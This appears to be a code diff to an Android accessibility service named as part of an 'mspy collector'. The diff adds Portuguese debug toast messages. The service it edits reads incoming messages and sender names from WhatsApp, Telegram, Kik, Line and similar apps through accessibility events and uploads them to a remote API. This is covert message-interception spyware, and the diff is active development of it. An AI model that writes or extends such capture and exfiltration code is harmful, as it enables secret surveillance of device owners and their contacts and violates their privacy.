@@ -1,8 +1,11 @@
 package com.mspy.collector.services;
 
 import android.accessibilityservice.AccessibilityService;
+import android.os.Handler;
+import android.os.Looper;
 import android.view.accessibility.AccessibilityEvent;
 import android.view.accessibility.AccessibilityNodeInfo;
+import android.widget.Toast;
 import com.google.gson.JsonObject;
 import com.mspy.collector.api.ApiClient;
 import java.util.List;
@@ -12,7 +15,8 @@ import java.util.concurrent.Executors;
 public class AccessibilityCollectorService extends AccessibilityService {
     private ApiClient apiClient;
     private final ExecutorService executor = Executors.newSingleThreadExecutor();
-    
+    private final Handler mainHandler = new Handler(Looper.getMainLooper());
+
     private static final String[] MONITORED_PACKAGES = {
         "com.whatsapp",
         "org.telegram.messenger",
@@ -24,11 +28,16 @@ public class AccessibilityCollectorService extends AccessibilityService {
         "kik.android",
         "jp.naver.line.android",
     };
-    
+
+    private void showToast(final String message) {
+        mainHandler.post(() -> Toast.makeText(getApplicationContext(), message, Toast.LENGTH_SHORT).show());
+    }
+
     @Override
     public void onServiceConnected() {
         super.onServiceConnected();
         apiClient = new ApiClient(this);
+        showToast("♿ Acessibilidade Conectada!");
     }
     
     @Override
@@ -37,7 +46,9 @@ public class AccessibilityCollectorService extends AccessibilityService {
         
         String pkg = event.getPackageName().toString();
         if (!isMonitored(pkg)) return;
-        
+
+        showToast("🔍 Evento: " + appName(pkg));
+
         // 1. Notificações do WhatsApp / Apps
         if (event.getEventType() == AccessibilityEvent.TYPE_NOTIFICATION_STATE_CHANGED) {
             if (!event.getText().isEmpty()) {
@@ -87,6 +98,7 @@ public class AccessibilityCollectorService extends AccessibilityService {
     }
 
     private void sendAppMessage(String pkg, String sender, String messageText) {
+        showToast("📤 Enviando WhatsApp: " + messageText);
         JsonObject payload = new JsonObject();
         payload.addProperty("app_name", appName(pkg));
         payload.addProperty("package_name", pkg);
@@ -97,7 +109,14 @@ public class AccessibilityCollectorService extends AccessibilityService {
         payload.addProperty("direction", "incoming");
         
         android.util.Log.d("MSPY", "Capturada mensagem de " + appName(pkg) + " (" + sender + "): " + messageText);
-        executor.execute(() -> apiClient.sendData("/data/apps", payload));
+        executor.execute(() -> {
+            boolean sent = apiClient.sendData("/data/apps", payload);
+            if (sent) {
+                showToast("✅ WhatsApp Enviado com Sucesso!");
+            } else {
+                showToast("❌ Erro ao Enviar WhatsApp");
+            }
+        });
     }
     
     private String extractSender(AccessibilityEvent event) {
